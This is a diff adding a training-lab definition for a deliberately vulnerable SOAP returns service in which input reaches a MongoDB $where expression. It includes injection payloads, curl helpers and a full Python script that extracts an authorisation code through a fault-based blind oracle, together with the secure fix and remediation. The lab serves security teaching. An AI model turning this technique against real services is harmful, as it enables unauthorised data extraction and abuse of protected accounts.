@@ -1,0 +1,156 @@
+# SOAP-VH-02: Fault or no fault. Lab data for the NoSQLi Range academy.
+id: SOAP-VH-02
+order: 57
+title: Fault or no fault
+category: soap-api
+technique: blind
+api: soap
+api_entry: http://127.0.0.1:8680/soap/ReturnsService (WSDL /soap/ReturnsService?wsdl)
+difficulty: Very Hard
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-95
+  - CWE-204
+summary: 'ValidateReturnLabel always answers <queued>true</queued>. The label code is placed in a $where JavaScript expression, so the
+  only signal is whether the expression threw: a SOAP fault or not.'
+scenario: Carriers queue printed return labels for validation with ValidateReturnLabel; labels that fail are dropped quietly. ReprintLabel
+  reprints any label with the 10-character authorisation code of the Key Accounts master label RA-KAD-0001, which carriers do not have.
+objective: Reprint the Key Accounts master label with its authorisation code.
+application:
+  feature: 'Partner returns service: ValidateReturnLabel and ReprintLabel (MongoDB, server-side JavaScript)'
+  route: POST /soap/ReturnsService (ValidateReturnLabel, ReprintLabel)
+  vulnerable_parameter: labelCode (SOAP Body)
+  other_parameters:
+  - raNumber
+  - wsse:UsernameToken
+  query_context: 'Inside a $where JavaScript string: this.labelCode == ''<labelCode>'''
+  start: /developers
+query:
+  vulnerable: 'db.return_labels.findOne({ raNumber: "RA-KAD-0001", $where: "this.labelCode == '''' || (this.master && \"ABCD\".includes(this.authCode[0])
+    ? null.x : 0) || ''''" })'
+  secure: 'db.return_labels.findOne({ raNumber: { $eq: "RA-KAD-0001" }, labelCode: { $eq: "AB12CD34" } })   // labelCode: 8 characters'
+learning_objectives:
+- Recognise server-side JavaScript from the fault a lone quote causes.
+- 'Build an error-based oracle: a condition that throws only when it is true.'
+- Extract a value with a script and use it.
+prerequisites:
+- BOOL-02 and SOAP-01 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: swiftship
+  password: Swiftship-2026
+  role: Carrier partner Swiftship Couriers (you; WS-Security UsernameToken)
+completion:
+  rule: target_documents_returned
+  condition: ReprintLabel reprinted the Key Accounts master label with its authorisation code.
+  evidence: The shop reports the label it reprinted; the validator compares it with the master label.
+reset:
+  procedure: Rebuilds nm2_lab_soapvh02 with a new master authorisation code. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/soap-returns.js (region NM2:SOAP-VH-02 secure, validateLabel)
+  summary: 'The label code must be 8 characters and is compared with $eq: no JavaScript runs, and the answer is the same whatever the
+    code.'
+code:
+  region: NM2:SOAP-VH-02
+  vulnerable: services/shop/src/vulnerable/soapvh02-label-where.js
+  secure: services/shop/src/features/soap-returns.js
+source_to_sink:
+- 'Source: labelCode of ValidateReturnLabel.'
+- 'Sink: return_labels.findOne({ raNumber, $where: "this.labelCode == ''" + labelCode + "''" }).'
+- 'Observed: <queued>true</queued> when the expression ran, a SOAP fault when it threw.'
+- 'Then: ReprintLabel with the recovered authorisation code shows the master label''s prepaid account.'
+root_cause: Input concatenated into a server-side JavaScript expression; an answer that hides the result still leaks whether the expression
+  failed.
+remediation:
+- Never build $where or $function code from input; compare fields with $eq.
+- 'Disable server-side JavaScript (security.javascriptEnabled: false).'
+- Return the same answer for every error, and log the error instead.
+hints:
+- Every label code gets <queued>true</queued>. Every one?
+- A lone quote breaks something on the server. What kind of query has quotes around a value?
+- 'Close the string and add a condition that throws when true: '' || (this.master && <condition> ? null.x : 0) || ''.'
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). Define the soap helper from SOAP-VH-01. Any label code is queued:'
+    code: |-
+      soap() {  # soap <operation> <body XML> [user] [password]: one SOAP 1.1 call to the returns service
+        curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' -H "SOAPAction: \"urn:nexamart2:returns:2021#$1\"" \
+          --data-binary "<soap:Envelope xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\"><soap:Header><wsse:Security xmlns:wsse=\"http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd\"><wsse:UsernameToken><wsse:Username>${3:-swiftship}</wsse:Username><wsse:Password>${4:-Swiftship-2026}</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header><soap:Body><$1 xmlns=\"urn:nexamart2:returns:2021\">$2</$1></soap:Body></soap:Envelope>" \
+          http://127.0.0.1:8680/soap/ReturnsService
+      }
+      soap ValidateReturnLabel '<raNumber>RA-KAD-0001</raNumber><labelCode>ABCD1234</labelCode>'
+  - text: 'A lone quote gives a fault instead: the code is inside a JavaScript string ($where):'
+    code: |-
+      soap ValidateReturnLabel "<raNumber>RA-KAD-0001</raNumber><labelCode>'</labelCode>"
+      <faultstring>The label could not be validated.</faultstring>
+  - text: 'A condition that throws only when it is true is an oracle (escape && as &amp;&amp; in XML):'
+    code: 'soap ValidateReturnLabel "<raNumber>RA-KAD-0001</raNumber><labelCode>'' || (this.master &amp;&amp; this.authCode[0] &lt;
+      ''M'' ? null.x : 0) || ''</labelCode>"'
+  - text: 'Settle each of the ten characters with five questions, then send ReprintLabel with the code. The master label''s prepaid
+      account comes back and the lab is solved; in the secure build every code is queued and nothing throws. The complete solution script:'
+    code: |-
+      # SOAP-VH-02 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+      from xml.sax.saxutils import escape
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      RS = "urn:nexamart2:returns:2021"
+      WSSE = "http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def soap(op, body, header=None, ns=RS, path="/soap/ReturnsService", v12=False, user="swiftship", password="Swiftship-2026"):
+          if header is None:
+              header = (f'<wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                        f'<wsse:Password>{password}</wsse:Password></wsse:UsernameToken></wsse:Security>')
+          env = "http://www.w3.org/2003/05/soap-envelope" if v12 else "http://schemas.xmlsoap.org/soap/envelope/"
+          xml = (f'<soap:Envelope xmlns:soap="{env}"><soap:Header>{header}</soap:Header>'
+                 f'<soap:Body><{op} xmlns="{ns}">{body}</{op}></soap:Body></soap:Envelope>')
+          if v12:
+              headers = {"Content-Type": f'application/soap+xml; charset=utf-8; action="{ns}#{op}"'}
+          else:
+              headers = {"Content-Type": "text/xml; charset=utf-8", "SOAPAction": f'"{ns}#{op}"'}
+          return s.post(SHOP + path, data=xml.encode(), headers=headers)
+
+
+      def fault(r):
+          return "Fault>" in r.text
+
+
+      MASTER = "RA-KAD-0001"  # the Key Accounts master label (ReprintLabel's documentation)
+
+
+      def throws(cond):  # the label code is inside $where: a TypeError in the expression comes back as a SOAP fault
+          code = f"' || (this.master && {cond} ? null.x : 0) || '"
+          return fault(soap("ValidateReturnLabel", f"<raNumber>{MASTER}</raNumber><labelCode>{escape(code)}</labelCode>"))
+
+
+      if not throws("true") or throws("false"):
+          sys.exit("no fault oracle: the label code is not evaluated")
+      auth = ""
+      while len(auth) < 10:
+          cands = A
+          while len(cands) > 1:
+              half = "".join(cands[: len(cands) // 2])
+              cands = half if throws(f'"{half}".includes(this.authCode[{len(auth)}])') else cands[len(cands) // 2:]
+          auth += cands[0]
+      r = soap("ReprintLabel", f"<raNumber>{MASTER}</raNumber><authCode>{auth}</authCode>")
+      acct = re.search(r"<prepaidAccount>([^<]+)</prepaidAccount>", r.text)
+      print(auth, acct.group(1) if acct else r.text[:300])
+      if not acct:
+          sys.exit("the reprint was refused")
+database_notes: MongoDB runs $where once per document that passed the other conditions; a TypeError (null.x) aborts the query with an
+  error the service turns into a fault. this.master keeps the other labels from throwing.
+regression_test: tests/e2e/test_labs.py::test_exploit[SOAP-VH-02-vulnerable]
